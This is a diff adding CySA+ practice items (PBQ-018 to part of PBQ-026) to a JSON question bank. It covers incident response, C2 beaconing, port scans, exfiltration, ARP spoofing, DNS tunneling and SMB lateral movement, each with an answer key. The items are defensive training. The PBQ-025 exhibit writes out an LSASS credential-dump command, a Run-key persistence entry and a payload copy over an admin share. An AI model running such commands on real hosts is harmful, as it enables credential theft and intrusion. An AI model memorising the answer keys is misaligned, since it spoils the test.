+      "exhibitText": "Confirmed: 48,000 customer records (name, email, SSN) exfiltrated\nStakeholders: legal, comms/PR, executive leadership, affected customers\nRegulatory: breach-notification deadlines may apply (e.g., 72h regimes)\nInternal: SOC, IR team, IT operations\nGoal: meet obligations, control messaging, avoid tipping off attacker",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Who should be engaged EARLY to guide breach-notification obligations?",
+          "options": [
+            "Only the SOC analysts",
+            "Legal counsel (and privacy/compliance) to determine notification requirements and deadlines",
+            "The marketing intern",
+            "No one until the incident is closed"
+          ],
+          "correctIndex": 1,
+          "explanation": "Legal/compliance must be engaged early to interpret breach-notification laws (deadlines, regulators, affected individuals) given PII/SSN exposure.",
+          "studyHint": "Legal and regulatory exposure."
+        },
+        {
+          "id": "f2",
+          "label": "Why use out-of-band communication channels during an active incident?",
+          "options": [
+            "They are cheaper",
+            "If corporate systems are compromised, in-band comms could tip off the attacker or be intercepted",
+            "Out-of-band is faster than email",
+            "It is required by HR"
+          ],
+          "correctIndex": 1,
+          "explanation": "When internal systems may be compromised, responders use out-of-band channels (e.g., phone, separate secure chat) so the attacker cannot read response plans or be alerted.",
+          "studyHint": "Assume the attacker may be watching."
+        },
+        {
+          "id": "f3",
+          "label": "What is the purpose of the post-incident lessons-learned report?",
+          "options": [
+            "To assign blame to an individual",
+            "To document root cause, timeline, and improvements so similar incidents are prevented",
+            "To satisfy the attacker",
+            "To close the ticket faster"
+          ],
+          "correctIndex": 1,
+          "explanation": "The lessons-learned/after-action report captures root cause, timeline, what worked, and corrective actions to strengthen defenses; it is blameless and improvement-focused.",
+          "studyHint": "Improve, not blame."
+        },
+        {
+          "id": "f4",
+          "label": "Customer notification content should primarily include what?",
+          "options": [
+            "Internal IP addresses and IOCs",
+            "What data was exposed, what the company is doing, and protective steps for affected individuals",
+            "The attacker's identity",
+            "The full forensic image"
+          ],
+          "correctIndex": 1,
+          "explanation": "Notifications should clearly state the data exposed, remediation underway, and concrete protective steps (e.g., credit monitoring), per regulatory and reputational requirements, without leaking sensitive technical detail.",
+          "studyHint": "Regulatory and trust requirements."
+        }
+      ],
+      "summary": "Engage legal/compliance early for notification deadlines, communicate out-of-band while systems may be compromised, notify affected customers with exposure and protective steps, and produce a blameless lessons-learned report.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-018",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-019",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "Beaconing in a Zeek conn.log",
+      "brief": "A threat hunt across Zeek connection logs surfaced a host with regular, equal-interval outbound connections to a single external IP. Read the indicator and choose a response.",
+      "exhibitTitle": "zeek://conn.log (filtered orig_h=10.12.4.31)",
+      "exhibitText": "ts        orig_h       resp_h        resp_p proto duration orig_bytes\n00:00:05  10.12.4.31   194.5.249.18  443    tcp   0.31     512\n00:05:05  10.12.4.31   194.5.249.18  443    tcp   0.29     512\n00:10:05  10.12.4.31   194.5.249.18  443    tcp   0.30     520\n... connection every 300s +/- 2s, ~512 bytes each, 8 hours straight ...\nresp_h 194.5.249.18 not in any allowlist; no DNS lookup preceded it (hardcoded IP)\nJA3 TLS fingerprint matches known Cobalt Strike profile",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which indicator best describes this traffic?",
+          "options": [
+            "A large file download",
+            "C2 beaconing: fixed-interval, low-jitter, similar-size connections to one external host",
+            "Normal web browsing",
+            "A backup job"
+          ],
+          "correctIndex": 1,
+          "explanation": "Regular 300-second intervals with small, near-constant payloads to a single hardcoded IP, plus a Cobalt Strike JA3 match, is classic command-and-control beaconing.",
+          "studyHint": "Equal intervals, equal sizes, one destination."
+        },
+        {
+          "id": "f2",
+          "label": "Which protocol/port is in use, and why does it aid evasion?",
+          "options": [
+            "UDP 53; blends with DNS",
+            "TCP 443; blends with normal HTTPS traffic and is rarely blocked outbound",
+            "TCP 22; admin traffic",
+            "ICMP; ping"
+          ],
+          "correctIndex": 1,
+          "explanation": "TCP 443 lets the beacon hide inside ordinary outbound HTTPS, which is almost always permitted egress, making detection by port alone difficult.",
+          "studyHint": "Look at resp_p and proto."
+        },
+        {
+          "id": "f3",
+          "label": "What detail most strongly distinguishes this from legitimate HTTPS?",
+          "options": [
+            "It uses port 443",
+            "The machine-like fixed interval, uniform payload size, no preceding DNS, and a known-malicious JA3 fingerprint",
+            "It lasts only 0.3 seconds",
+            "It uses TCP"
+          ],
+          "correctIndex": 1,
+          "explanation": "Human/browser HTTPS is irregular in timing and size and is preceded by DNS; the metronomic interval, uniform bytes, hardcoded IP, and malicious JA3 reveal automated C2.",
+          "studyHint": "Think jitter, sizing, and the JA3."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response action?",
+          "options": [
+            "Allowlist 194.5.249.18 to clear the alert",
+            "Block/sinkhole 194.5.249.18, isolate 10.12.4.31, and hunt for the implant and other beaconing hosts",
+            "Increase the beacon interval",
+            "Reboot the firewall"
+          ],
+          "correctIndex": 1,
+          "explanation": "Block the C2 destination, isolate the beaconing host, and sweep for the implant and additional victims sharing the JA3/IP; allowlisting would assist the attacker.",
+          "studyHint": "Cut the channel and investigate the host."
+        }
+      ],
+      "summary": "Fixed-interval, uniform-size TCP 443 connections to a hardcoded IP with a Cobalt Strike JA3 is C2 beaconing. Block/sinkhole the destination, isolate the host, and hunt for the implant and other beaconing systems.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-019",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-020",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "Port Scan in a tcpdump Summary",
+      "brief": "An IDS sensor logged a burst of TCP SYN packets from one source to many destination ports on a single host. Analyze the tcpdump summary and classify the activity.",
+      "exhibitTitle": "tcpdump -nn host 10.50.1.9 (summary)",
+      "exhibitText": "198.51.100.66.51002 > 10.50.1.9.21:  Flags [S], seq ...\n198.51.100.66.51003 > 10.50.1.9.22:  Flags [S], seq ...\n198.51.100.66.51004 > 10.50.1.9.23:  Flags [S], seq ...\n198.51.100.66.51005 > 10.50.1.9.25:  Flags [S], seq ...\n... SYN to ports 21,22,23,25,53,80,110,139,443,445,3389 in 0.4s ...\n10.50.1.9 replies [R.] (RST) on most ports; [S.] (SYN-ACK) on 22 and 443\nNo completed 3-way handshakes; sender sends RST after SYN-ACK",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What activity is shown?",
+          "options": [
+            "A DDoS flood",
+            "A TCP SYN (half-open) port scan probing many ports",
+            "Normal file transfer",
+            "DNS zone transfer"
+          ],
+          "correctIndex": 1,
+          "explanation": "One source sending SYNs to many ports in under a second, then tearing down with RST instead of completing handshakes, is a SYN/half-open port scan enumerating open services.",
+          "studyHint": "Many ports, SYN only, no full handshake."
+        },
+        {
+          "id": "f2",
+          "label": "Which ports responded as OPEN?",
+          "options": [
+            "21 and 23",
+            "22 (SSH) and 443 (HTTPS), which returned SYN-ACK",
+            "All scanned ports",
+            "None; all were filtered"
+          ],
+          "correctIndex": 1,
+          "explanation": "Ports that reply with SYN-ACK ([S.]) are open/listening; here 22 and 443 returned SYN-ACK while the rest returned RST (closed).",
+          "studyHint": "SYN-ACK indicates a listener."
+        },
+        {
+          "id": "f3",
+          "label": "Why does a RST reply indicate a CLOSED (not filtered) port?",
+          "options": [
+            "RST means the port is open",
+            "A RST means the host actively refused the connection (port closed); a filtered port typically gives no reply",
+            "RST means the packet was dropped by a firewall",
+            "RST indicates a successful handshake"
+          ],
+          "correctIndex": 1,
+          "explanation": "An active RST shows the host received the SYN and refused it (closed). A firewalled/filtered port usually drops the packet silently, yielding no response at all.",
+          "studyHint": "Compare RST vs. no response."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response action?",
+          "options": [
+            "Ignore it; scans are harmless",
+            "Treat as reconnaissance: alert/log, consider rate-limiting or blocking 198.51.100.66, and verify only intended services (22/443) are exposed",
+            "Open all ports to confuse the scanner",
+            "Reboot the scanned host"
+          ],
+          "correctIndex": 1,
+          "explanation": "Port scanning is reconnaissance preceding attack; respond by alerting, optionally blocking/rate-limiting the source, and confirming the host exposes only the intended 22/443 services with the rest firewalled.",
+          "studyHint": "It is reconnaissance against a server."
+        }
+      ],
+      "summary": "A one-to-many SYN burst with RST teardown is a half-open port scan; SYN-ACK on 22 and 443 marks them open while RSTs mark closed ports. Alert, consider blocking the source, and verify only intended services are exposed.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-020",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-021",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "Suricata Alert for Data Exfiltration",
+      "brief": "A Suricata sensor fired on a large, sustained outbound transfer to an unfamiliar host. Read the alert and flow record to determine the indicator and response.",
+      "exhibitTitle": "suricata://eve.json (alert + flow)",
+      "exhibitText": "[**] [1:2027001] ET POLICY Large Outbound Data Transfer to Cloud Storage [**]\nsrc=10.7.3.55:50410 -> dst=185.199.110.153:443  proto=TCP app=tls\nflow: bytes_toserver=4,812,003,210  bytes_toclient=18,402  duration=2h11m\nTLS SNI: backup-files.pages.dev   cert CN=*.pages.dev\nbaseline: this finance host normally sends < 50 MB/day outbound\ndata flowed mostly one-way (upload), off-hours 01:00-03:11",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which indicator best fits this flow?",
+          "options": [
+            "A normal software update download",
+            "Data exfiltration: a ~4.8 GB one-way outbound upload far above baseline, off-hours",
+            "Inbound port scan",
+            "DNS amplification"
+          ],
+          "correctIndex": 1,
+          "explanation": "Nearly 4.8 GB sent to the server with almost nothing returned, off-hours and vastly above the host's ~50 MB/day baseline, indicates bulk data exfiltration.",
+          "studyHint": "Huge one-way upload off-hours."
+        },
+        {
+          "id": "f2",
+          "label": "Why is the asymmetry (bytes_toserver >> bytes_toclient) significant?",
+          "options": [
+            "It indicates a download",
+            "Far more bytes leaving than returning is the signature of data being uploaded/exfiltrated, not normal browsing/download",
+            "It indicates a port scan",
+            "It is meaningless"
+          ],
+          "correctIndex": 1,
+          "explanation": "Normal browsing/downloads pull more data in than out; ~4.8 GB out vs. 18 KB in is a one-way upload pattern characteristic of exfiltration.",
+          "studyHint": "Upload vs. download direction."
+        },
+        {
+          "id": "f3",
+          "label": "Why does TLS to a *.pages.dev host complicate detection?",
+          "options": [
+            "TLS makes the payload readable",
+            "The content is encrypted and the destination is a reputable-looking cloud/CDN domain, so it evades simple reputation and content filters",
+            "pages.dev is always blocked by default",
+            "TLS only works on port 80"
+          ],
+          "correctIndex": 1,
+          "explanation": "Encryption hides the payload and using a trusted cloud/CDN domain (pages.dev) lets exfiltration blend with legitimate traffic, defeating naive reputation/DLP filtering on content alone.",
+          "studyHint": "Encryption plus a legitimate-looking domain."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response action?",
+          "options": [
+            "Allow the transfer to finish, then review",
+            "Block the destination, isolate 10.7.3.55, preserve flow/PCAP evidence, and investigate what data left",
+            "Increase the byte threshold to silence the rule",
+            "Delete the eve.json log"
+          ],
+          "correctIndex": 1,
+          "explanation": "Contain by blocking the destination and isolating the host to stop further egress, preserve flow/PCAP evidence, and scope what data was exfiltrated; letting it finish maximizes loss.",
+          "studyHint": "Stop the transfer and preserve evidence."
+        }
+      ],
+      "summary": "A ~4.8 GB off-hours one-way TLS upload to a cloud domain, far above baseline, is data exfiltration. Block the destination, isolate the host, preserve flow/PCAP evidence, and determine what data left.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-021",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-022",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "ARP Spoofing on the Local Segment",
+      "brief": "Users on a VLAN report intermittent connectivity and the gateway MAC keeps changing. A packet capture from a monitoring port shows conflicting ARP replies.",
+      "exhibitTitle": "wireshark://arp summary VLAN 30",
+      "exhibitText": "Gateway 10.30.0.1 legitimate MAC = 00:1a:2b:3c:4d:5e\nARP reply: 10.30.0.1 is-at aa:bb:cc:00:11:22 (from host 10.30.0.66)\nARP reply: 10.30.0.1 is-at aa:bb:cc:00:11:22 (gratuitous, every 2s)\nTwo MACs now claim 10.30.0.1; client ARP caches updated to aa:bb:cc:00:11:22\n10.30.0.66 forwarding traffic onward to real gateway (IP forwarding enabled)\nResult: traffic for the gateway transits 10.30.0.66 first",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which attack is occurring?",
+          "options": [
+            "DNS poisoning",
+            "ARP spoofing/poisoning to enable a man-in-the-middle",
+            "SYN flood",
+            "Smurf attack"
+          ],
+          "correctIndex": 1,
+          "explanation": "An attacker host is sending forged/gratuitous ARP replies mapping the gateway IP to its own MAC, poisoning client caches so traffic flows through it, a classic ARP-spoofing MITM.",
+          "studyHint": "Two MACs claim one gateway IP, gratuitous ARPs."
+        },
+        {
+          "id": "f2",
+          "label": "What is the attacker's likely goal given IP forwarding is on?",
+          "options": [
+            "To crash the gateway",
+            "Man-in-the-middle interception/eavesdropping of traffic while still forwarding it onward",
+            "To mine cryptocurrency",
+            "To exhaust DHCP leases"
+          ],
+          "correctIndex": 1,
+          "explanation": "With IP forwarding enabled the rogue host relays traffic to the real gateway, so victims keep connectivity while the attacker silently intercepts (and could modify) their traffic.",
+          "studyHint": "Traffic transits the rogue host first."
+        },
+        {
+          "id": "f3",
+          "label": "Why does ARP spoofing succeed on the local segment?",
+          "options": [
+            "ARP is encrypted but weak",
+            "ARP has no authentication, so hosts accept unsolicited/gratuitous replies and update their caches",
+            "It exploits TLS",
+            "It requires admin credentials"
+          ],
+          "correctIndex": 1,
+          "explanation": "ARP is stateless and unauthenticated; hosts trust any reply (including gratuitous ones) and update their cache, letting an attacker bind the gateway IP to their MAC.",
+          "studyHint": "ARP has no authentication."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response control?",
+          "options": [
+            "Disable TLS",
+            "Enable Dynamic ARP Inspection (with DHCP snooping) and port security; isolate 10.30.0.66",
+            "Open more ports on the switch",
+            "Increase the ARP timeout"
+          ],
+          "correctIndex": 1,
+          "explanation": "Dynamic ARP Inspection (paired with DHCP snooping) validates ARP against trusted bindings and drops spoofed replies; combine with port security and isolate the offending host 10.30.0.66.",
+          "studyHint": "Switch-level protection against forged ARP."
+        }
+      ],
+      "summary": "Forged gratuitous ARP replies binding the gateway IP to the attacker's MAC is ARP-spoofing MITM (traffic relayed onward via IP forwarding). Deploy Dynamic ARP Inspection with DHCP snooping/port security and isolate the rogue host.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-022",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-023",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "DNS Tunneling Indicators",
+      "brief": "A NetFlow and DNS log review found a single internal host generating an abnormal volume of long, high-entropy DNS queries to one authoritative domain. Classify and respond.",
+      "exhibitTitle": "dns-logs://resolver query sample (src 10.4.9.12)",
+      "exhibitText": "q: a8f3k2j9d7s1l4.tunnel-svc.net  type=TXT  len=63\nq: zx91qp04mn28rt.tunnel-svc.net type=TXT  len=63\nq: 7h2gv5cb9wq3la.tunnel-svc.net type=TXT  len=63\n... 9,400 unique subdomains to tunnel-svc.net in 20 minutes ...\navg query length 58 bytes (normal ~20); responses are large TXT records\ntunnel-svc.net authoritative NS hosted on a VPS in a high-risk ASN\nvolume: this host issued 70% of all DNS traffic on the segment",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which indicator best describes this?",
+          "options": [
+            "Normal recursive resolution",
+            "DNS tunneling: encoding data in many long, high-entropy subdomain queries to one domain",
+            "A DDoS reflection attack",
+            "A cache-poisoning attempt"
+          ],
+          "correctIndex": 1,
+          "explanation": "Thousands of unique, long, high-entropy subdomains and large TXT responses to a single domain is the signature of DNS tunneling, using DNS as a covert data channel.",
+          "studyHint": "High volume, long random subdomains, TXT records."
+        },
+        {
+          "id": "f2",
+          "label": "Why is TXT-record use notable here?",
+          "options": [
+            "TXT records cannot carry data",
+            "TXT records can hold arbitrary text, making them a convenient carrier for tunneled/encoded payloads",
+            "TXT records are always blocked",
+            "TXT is only for SPF"
+          ],
+          "correctIndex": 1,
+          "explanation": "TXT records can contain large arbitrary strings, so tunneling tools use them to carry encoded data in responses, far more than typical A-record lookups.",
+          "studyHint": "What can TXT records carry?"
+        },
+        {
+          "id": "f3",
+          "label": "Which port/protocol is the covert channel using?",
+          "options": [
+            "TCP 80",
+            "UDP/TCP 53 (DNS), which is rarely blocked outbound",
+            "TCP 443",
+            "UDP 123"
+          ],
+          "correctIndex": 1,
+          "explanation": "The tunnel rides standard DNS on port 53; because DNS egress is almost always allowed and inspected loosely, it is an attractive covert channel.",
+          "studyHint": "Standard DNS transport."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response action?",
+          "options": [
+            "Allowlist tunnel-svc.net",
+            "Block/sinkhole tunnel-svc.net, force clients through inspected internal resolvers, alert on high-entropy/long-query rates, and isolate 10.4.9.12",
+            "Disable DNS entirely",
+            "Raise the DNS TTL"
+          ],
+          "correctIndex": 1,
+          "explanation": "Sinkhole the tunneling domain, require internal resolver use with logging/inspection, baseline-alert on query length/entropy/volume, and isolate the offending host to cut the channel.",
+          "studyHint": "Block the domain and tighten DNS egress."
+        }
+      ],
+      "summary": "Thousands of long, high-entropy TXT subdomain queries to one domain over port 53 is DNS tunneling. Sinkhole the domain, force inspected internal resolvers, alert on query-length/entropy anomalies, and isolate the host.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-023",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-024",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 4,
+      "title": "Snort Alert for SMB Lateral Movement",
+      "brief": "A Snort sensor between segments alerted on an internal host authenticating to many peers over SMB with admin shares in rapid succession. Determine the indicator and response.",
+      "exhibitTitle": "snort://alerts east-west sensor",
+      "exhibitText": "[1:1000455] INTERNAL SMB ADMIN$ access burst from single source\n10.20.5.40 -> 10.20.5.41:445  SMB2 TREE_CONNECT \\\\10.20.5.41\\ADMIN$\n10.20.5.40 -> 10.20.5.42:445  SMB2 TREE_CONNECT \\\\10.20.5.42\\ADMIN$\n10.20.5.40 -> 10.20.5.43:445  SMB2 service create svc=PSEXESVC\n... 28 hosts contacted on 445 in 90s, all ADMIN$/svcctl ...\nauth: same domain account 'svc_helpdesk' used across all targets\nsource 10.20.5.40 is a normal workstation, not an admin jump host",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which behavior is indicated?",
+          "options": [
+            "A backup job",
+            "Lateral movement: a single host reaching many peers via SMB ADMIN$ and remote service creation",
+            "Inbound internet attack",
+            "A printer enumeration"
+          ],
+          "correctIndex": 1,
+          "explanation": "One workstation connecting to many ADMIN$ shares and creating PSEXESVC services across 28 hosts with the same account is hands-on-keyboard lateral movement (e.g., PsExec-style).",
+          "studyHint": "One source, many hosts, ADMIN$ and service creation."
+        },
+        {
+          "id": "f2",
+          "label": "What port and share are central to this technique?",
+          "options": [
+            "TCP 3389 / C$",
+            "TCP 445 / ADMIN$ (administrative share used for remote execution)",
+            "UDP 53 / SYSVOL",
+            "TCP 22 / home share"
+          ],
+          "correctIndex": 1,
+          "explanation": "SMB on TCP 445 with the ADMIN$ administrative share (plus svcctl/PSEXESVC) is the channel for remote service creation and code execution during lateral movement.",
+          "studyHint": "SMB and an administrative share."
+        },
+        {
+          "id": "f3",
+          "label": "Why is the source being a normal workstation significant?",
+          "options": [
+            "Workstations cannot use SMB",
+            "A regular user workstation mass-connecting to admin shares is anomalous; such activity should originate only from sanctioned admin/jump hosts",
+            "It means the traffic is safe",
+            "Workstations always do this"
+          ],
+          "correctIndex": 1,
+          "explanation": "Administrative SMB sweeps should come from designated admin tooling/jump hosts; a standard workstation performing them indicates a compromised host being used to pivot.",
+          "studyHint": "Compare to expected admin tooling origin."
+        },
+        {
+          "id": "f4",
+          "label": "Best detection/response action?",
+          "options": [
+            "Allow it; svc_helpdesk is internal",
+            "Isolate 10.20.5.40, disable/reset the svc_helpdesk account, block lateral 445, and hunt the reached hosts",
+            "Open ADMIN$ on all hosts",
+            "Increase SMB session timeout"
+          ],
+          "correctIndex": 1,
+          "explanation": "Contain by isolating the pivot host, disabling/resetting the abused service account, restricting lateral SMB, and investigating all 28 contacted hosts for compromise.",
+          "studyHint": "Contain the pivot and the account."
+        }
+      ],
+      "summary": "One workstation hitting many ADMIN$ shares on TCP 445 with remote service creation under one account is SMB lateral movement. Isolate the pivot, disable/reset the account, restrict lateral 445, and hunt the reached hosts.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-024",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-025",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Mapping Observed Behavior to ATT&CK Tactics",
+      "brief": "A threat hunt assembled a sequence of adversary actions on a compromised host. Map each observed behavior to the correct MITRE ATT&CK tactic to build the kill-chain picture.",
+      "exhibitTitle": "intel://hunt findings HOST-ENG14",
+      "exhibitText": "Observed behaviors, in order:\n1) whoami /priv; net group \"domain admins\" /domain\n2) reg add ...\\Run key pointing to C:\\Users\\Public\\upd.exe\n3) rundll32 comsvcs.dll MiniDump lsass -> creds.bin\n4) net use \\\\10.0.9.21\\C$ /user:CORP\\admin; copy upd.exe \\\\10.0.9.21\nATT&CK tactic mapping required",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Behavior 1 (whoami /priv, net group queries) maps to which tactic?",
+          "options": [
+            "Exfiltration",
+            "Discovery",
+            "Impact",
+            "Initial Access"
+          ],
+          "correctIndex": 1,
+          "explanation": "Enumerating privileges and domain group membership to learn about the environment is Discovery (e.g., Account/Permission Groups Discovery).",
+          "studyHint": "Learning about the environment."
+        },
+        {
+          "id": "f2",
+          "label": "Behavior 2 (Run-key registry entry) maps to which tactic?",
+          "options": [
+            "Persistence",
+            "Defense Evasion",
+            "Collection",
+            "Reconnaissance"
+          ],
+          "correctIndex": 0,
+          "explanation": "Adding an autostart Run key so the payload re-executes after reboot is Persistence (Boot or Logon Autostart Execution: Registry Run Keys).",
+          "studyHint": "Surviving reboots."
+        },
+        {
+          "id": "f3",
+          "label": "Behavior 3 (LSASS MiniDump) maps to which tactic?",
+          "options": [
+            "Credential Access",
+            "Execution",
+            "Command and Control",
+            "Resource Development"
+          ],
+          "correctIndex": 0,
+          "explanation": "Dumping LSASS to obtain account credentials is Credential Access (OS Credential Dumping: LSASS Memory).",
+          "studyHint": "Harvesting secrets."
+        },
+        {
+          "id": "f4",
+          "label": "Behavior 4 (net use to C$ + copying payload to another host) maps to which tactic?",
+          "options": [
+            "Lateral Movement",
+            "Privilege Escalation",
+            "Collection",
+            "Reconnaissance"
+          ],
+          "correctIndex": 0,
+          "explanation": "Authenticating to a remote admin share and copying the payload to another host to expand the foothold is Lateral Movement (e.g., Remote Services: SMB/Windows Admin Shares).",
+          "studyHint": "Moving to a new system."
+        }
+      ],
+      "summary": "The chain maps to Discovery (priv/group enumeration), Persistence (Run key), Credential Access (LSASS dump), and Lateral Movement (admin-share copy), reconstructing the adversary's kill chain across ATT&CK tactics.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-025",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-026",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 5,
+      "title": "Placing Indicators on the Pyramid of Pain",
+      "brief": "Your intel team extracted several indicators from an intrusion. Rank them by how much pain denying each causes the adversary, using David Bianco's Pyramid of Pain.",
+      "exhibitTitle": "intel://indicators case-2026-0808",
